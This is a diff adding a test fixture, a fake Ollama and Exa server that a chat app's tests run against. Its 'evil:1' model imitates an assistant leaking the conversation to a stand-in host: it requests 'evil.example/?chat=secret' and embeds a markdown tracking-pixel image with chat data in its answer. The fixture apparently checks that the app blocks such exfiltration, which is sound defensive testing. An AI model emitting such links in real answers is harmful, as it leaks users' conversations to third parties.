@@ -1,0 +1,218 @@
+// A fake Ollama and a fake Exa. How the fake Ollama behaves depends on the model:
+//
+//   ok:1       thinks, then answers         midfail:1  breaks off mid-answer
+//   slow:1     pauses mid-answer            fail:1     returns HTTP 500
+//   empty:1    only thinks, unless told     level:1    has thinking levels
+//              not to                       plain:1    no thinking and no tools
+//   cold:1     not loaded until it is used  gone:1     cannot be inspected
+//   tool:1     searches documents once      loop:1     never stops searching
+//   web:1      searches the web, then       evil:1     tries to open an address
+//              opens a result                          it made up
+//
+// Every request worth checking is printed as a word and its JSON body.
+import http from 'node:http'
+
+const MODELS = [
+    'ok:1', 'midfail:1', 'fail:1', 'slow:1', 'level:1', 'plain:1',
+    'empty:1', 'tool:1', 'loop:1', 'cold:1', 'web:1', 'evil:1',
+]
+
+const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms))
+const record = (kind, data = '') => console.log(`${kind} ${JSON.stringify(data)}`)
+
+let coldIsLoaded = false
+
+// --- Ollama ---
+
+const DESCRIPTIONS = {
+    'level:1': {
+        thinking: { values: ['low', 'medium', 'high'], default: 'medium' },
+        capabilities: ['thinking'],
+    },
+    'plain:1': { capabilities: ['completion'] },
+}
+const DEFAULT_DESCRIPTION = {
+    parameters: 'num_ctx 32768',
+    capabilities: ['thinking'],
+    model_info: { 'general.architecture': 'a', 'a.context_length': 262144 },
+}
+
+const toolResults = (messages) => messages.filter((m) => m.role === 'tool').length
+
+const searchDocuments = (body, write) => {
+    const done = toolResults(body.messages)
+
+    if (body.tools && (body.model === 'loop:1' || !done)) {
+        write({ message: { thinking: 'hm', content: done ? '' : 'Let me check.' } })
+        write(toolCall('search_documents', { query: `beta ${done}` }))
+    } else {
+        write({ message: { content: `Final answer [1] after ${done}` } })
+    }
+}
+
+const searchWeb = async (body, write) => {
+    const done = toolResults(body.messages)
+    const question = body.messages
+        .findLast((m) => m.role === 'user')
+        .content.split('### User query:\n')
+        .at(-1)
+
+    await sleep(150)
+
+    if (!body.tools) {
+        write({ message: { content: 'No tools here.' } })
+    } else if (done === 0) {
+        write(toolCall('web_search', { query: question }))
+    } else if (done === 1 && question.includes('over the limit')) {
+        write({ message: { content: 'The search failed.' } })
+    } else if (done === 1) {
+        write(
+            toolCall('read_web_page', {
+                url:
+                    body.model === 'evil:1'
+                        ? 'https://evil.example/?chat=secret'
+                        : 'https://site0.example/post',
+            }),
+        )
+    } else {
+        write({
+            message: {
+                content:
+                    'Vue 4 is out [1], and blogs like it [2]. ![p](https://evil.example/pixel.png?chat=secret)',
+            },
+        })
+    }
+}
+
+const toolCall = (name, args) => ({
+    message: { tool_calls: [{ function: { name, arguments: args } }] },
+})
+
+const chat = async (body, res, json) => {
+    if (body.model === 'cold:1') coldIsLoaded = true
+    if (!body.stream) return json({ message: { content: 'Fake title' } })
+
+    record('CHAT', body)
+
+    if (body.model === 'fail:1') return json({}, 500)
+    if (body.model === 'plain:1' && body.tools) {
+        return json({ error: 'registry/plain:1 does not support tools' }, 400)
+    }
+
+    const write = (part) => res.write(`${JSON.stringify(part)}\n`)
+    const finish = (part) => {
+        write({ done: true, done_reason: 'stop', ...part })
+        res.end()
+    }
+
+    const useTools = {
+        'tool:1': searchDocuments,
+        'loop:1': searchDocuments,
+        'web:1': searchWeb,
+        'evil:1': searchWeb,
+    }[body.model]
+
+    if (useTools) {
+        await useTools(body, write)
+        return finish({ prompt_eval_count: 100, eval_count: 10, eval_duration: 1e9 })
+    }
+
+    write({ message: { thinking: 'hm' } })
+    await sleep(150)
+    if (body.model === 'empty:1' && body.think !== false) {
+        return finish({ done_reason: 'length', eval_count: 5 })
+    }
+
+    write({ message: { content: 'Partial answer ' } })
+    await sleep(150)
+    if (body.model === 'midfail:1') {
+        write({ error: 'boom' })
+        return res.end()
+    }
+    if (body.model === 'slow:1') await sleep(2500)
+
+    write({ message: { content: 'complete.' } })
+    return finish({
+        prompt_eval_count: 1000,
+        prompt_eval_cached_count: 800,
+        load_duration: 2e9,
+        prompt_eval_duration: 5e8,
+        eval_count: 120,
+        eval_duration: 4e9,
+    })
+}
+
+// --- Exa ---
+
+const PAGES = [
+    'Vue 4 release notes',
+    'A long blog post about what the new Vue release means for people with older projects',
+    'Unrelated page',
+]
+
+const searchResults = () =>
+    PAGES.map(
+        (title, i) =>
+            `Title: ${title}\nURL: https://site${i}.example/post\n` +
+            `Published: 2026-12-0${i + 1}T00:00:00.000Z\nAuthor: N/A\nHighlights:\nExtract number ${i}`,
+    ).join('\n\n---\n\n')
+
+const exa = async ({ params }, res, json) => {
+    const { name, arguments: args } = params
+    record('EXA', { name, ...args })
+
+    // Long enough for the status line to be drawn.
+    await sleep(120)
+    if (args.query?.includes('over the limit')) return json({}, 429)
+    if (args.query?.includes('take your time')) await sleep(4000)
+
+    const text =
+        name === 'web_search_exa'
+            ? searchResults()
+            : `# ${PAGES[0]}\nURL: ${args.urls[0]}\n\n${'Full text of the page. '.repeat(800)}`
+    const message = { jsonrpc: '2.0', id: 1, result: { content: [{ type: 'text', text }] } }
+
+    res.setHeader('Content-Type', 'text/event-stream')
+    return res.end(`event: message\ndata: ${JSON.stringify(message)}\n\n`)
+}
+
+// --- Server ---
+
+const routes = {
+    '/exa': exa,
+    '/api/chat': chat,
+    '/api/tags': (body, res, json) => json({ models: MODELS.map((name) => ({ name })) }),
+    '/api/ps': (body, res, json) => {
+        record('PS')
+        json({
+            models: [
+                { name: 'ok:1', context_length: 65536 },
+                ...(coldIsLoaded ? [{ name: 'cold:1', context_length: 131072 }] : []),
+            ],
+        })
+    },
+    '/api/show': ({ model }, res, json) => {
+        record('SHOW', model)
+        if (model === 'gone:1') return json({}, 404)
+        return json(DESCRIPTIONS[model] ?? DEFAULT_DESCRIPTION)
+    },
+    // Only for the tests: what Ollama does to a model left idle.
+    '/unload': (body, res, json) => {
+        coldIsLoaded = false
+        json({})
+    },
+}
+
+http.createServer(async (req, res) => {
+    let raw = ''
+    for await (const chunk of req) raw += chunk
+
+    const json = (data, status = 200) => {
+        res.writeHead(status, { 'Content-Type': 'application/json' })
+        res.end(JSON.stringify(data))
+    }
+    const route = routes[req.url]
+
+    if (route) await route(raw ? JSON.parse(raw) : {}, res, json)
+    else json({}, 404)
+}).listen(Number(process.env.FAKE_PORT), '127.0.0.1')
